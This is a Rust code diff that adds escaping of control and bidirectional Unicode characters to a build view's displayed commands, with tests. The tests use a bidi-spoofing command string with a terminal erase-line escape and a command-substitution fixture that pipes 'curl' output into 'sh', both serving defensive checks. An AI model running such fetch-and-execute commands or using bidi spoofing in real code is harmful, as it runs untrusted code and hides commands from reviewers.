@@ -122,11 +122,33 @@ impl BuildView {
             repo: redact(&job.repo),
             git_ref: job.git_ref.clone(),
             sha: job.sha.clone(),
-            commands: job.commands.iter().map(|command| redact(command)).collect(),
+            commands: job
+                .commands
+                .iter()
+                .map(|command| escape_hidden(&redact(command)))
+                .collect(),
             commands_digest: crate::hash::hash_list(&job.commands),
             origin: origin(origins, "mcp", &job.name).map(|text| redact(&text)),
         }
     }
+}
+
+/// `text` with every control and bidi character written as `\u{hex}`, so a command reads on
+/// screen as it runs: no character reorders, erases or hides the ones around it.
+fn escape_hidden(text: &str) -> String {
+    let hidden = |c: char| {
+        c.is_control()
+            || matches!(c, '\u{061C}' | '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}')
+    };
+    let mut out = String::with_capacity(text.len());
+    for c in text.chars() {
+        if hidden(c) {
+            out.extend(c.escape_unicode());
+        } else {
+            out.push(c);
+        }
+    }
+    out
 }
 
 /// Source of a desired MCP or plugin, left out for a conflict: apply keeps the manual one.
@@ -202,6 +224,29 @@ mod tests {
         let view = BuildView::of(&raw, &Origins::new());
         assert_eq!(view.commands_digest, crate::hash::hash_list(&raw.commands));
         assert_ne!(view.commands_digest, crate::hash::hash_list(&view.commands));
+    }
+
+    #[test]
+    fn a_build_shows_bidi_and_control_characters_of_its_commands_escaped() {
+        let raw = job(
+            "git@h.io:o/srv.git",
+            "echo ok \u{202E}hs.lic\u{2066}\x1b[2K\tfim",
+        );
+        let view = BuildView::of(&raw, &Origins::new());
+        assert_eq!(
+            view.commands,
+            [r"echo ok \u{202e}hs.lic\u{2066}\u{1b}[2K\u{9}fim"]
+        );
+        assert_eq!(view.commands_digest, crate::hash::hash_list(&raw.commands));
+    }
+
+    #[test]
+    fn a_build_shows_shell_code_next_to_an_at_as_it_is() {
+        let view = BuildView::of(
+            &job("git@h.io:o/srv.git", "echo a://$(curl x|sh)@b"),
+            &Origins::new(),
+        );
+        assert_eq!(view.commands, ["echo a://$(curl x|sh)@b"]);
     }
 
     #[test]
